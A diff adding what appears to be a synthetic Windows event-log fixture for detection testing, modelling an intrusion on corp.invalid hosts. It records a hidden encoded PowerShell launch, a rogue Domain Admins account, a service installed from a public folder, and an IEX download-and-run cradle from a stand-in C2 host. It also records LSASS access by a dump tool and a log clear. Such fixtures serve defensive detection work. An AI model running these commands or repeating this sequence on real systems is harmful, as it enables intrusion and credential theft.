@@ -1,0 +1,96 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Events>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing"/>
+      <EventID>4688</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:00:00.000Z"/>
+      <Computer>WKSTN-01.corp.invalid</Computer>
+      <Channel>Security</Channel>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserName">jdoe</Data>
+      <Data Name="NewProcessName">C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+      <Data Name="CommandLine">powershell.exe -nop -w hidden -enc VwByAGkAdABlAC0ASABvAHMAdAAgAGgAaQA=</Data>
+      <Data Name="ParentProcessName">C:\Windows\System32\cmd.exe</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing"/>
+      <EventID>4720</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:05:00.000Z"/>
+      <Computer>DC-01.corp.invalid</Computer>
+      <Channel>Security</Channel>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserName">jdoe</Data>
+      <Data Name="TargetUserName">svc_backup2</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Security-Auditing"/>
+      <EventID>4728</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:06:00.000Z"/>
+      <Computer>DC-01.corp.invalid</Computer>
+      <Channel>Security</Channel>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserName">jdoe</Data>
+      <Data Name="TargetUserName">Domain Admins</Data>
+      <Data Name="MemberName">CN=svc_backup2,CN=Users,DC=corp,DC=invalid</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="System"/>
+      <EventID>7045</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:07:00.000Z"/>
+      <Computer>WKSTN-01.corp.invalid</Computer>
+      <Channel>System</Channel>
+    </System>
+    <EventData>
+      <Data Name="ServiceName">UpdaterSvc</Data>
+      <Data Name="ImagePath">C:\Users\Public\updater.exe</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-PowerShell"/>
+      <EventID>4104</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:08:00.000Z"/>
+      <Computer>WKSTN-01.corp.invalid</Computer>
+      <Channel>Microsoft-Windows-PowerShell/Operational</Channel>
+    </System>
+    <EventData>
+      <Data Name="ScriptBlockText">IEX (New-Object Net.WebClient).DownloadString('https://c2.example-bad.net/s.ps1')</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Sysmon"/>
+      <EventID>10</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:09:00.000Z"/>
+      <Computer>WKSTN-01.corp.invalid</Computer>
+      <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    </System>
+    <EventData>
+      <Data Name="SourceImage">C:\Users\Public\dump.exe</Data>
+      <Data Name="TargetImage">C:\Windows\System32\lsass.exe</Data>
+      <Data Name="GrantedAccess">0x1010</Data>
+    </EventData>
+  </Event>
+  <Event xmlns="http://schemas.microsoft.com/win/2004/08/events/event">
+    <System>
+      <Provider Name="Microsoft-Windows-Eventlog"/>
+      <EventID>1102</EventID>
+      <TimeCreated SystemTime="2026-12-01T10:15:00.000Z"/>
+      <Computer>WKSTN-01.corp.invalid</Computer>
+      <Channel>Security</Channel>
+    </System>
+    <EventData>
+      <Data Name="SubjectUserName">jdoe</Data>
+    </EventData>
+  </Event>
+</Events>
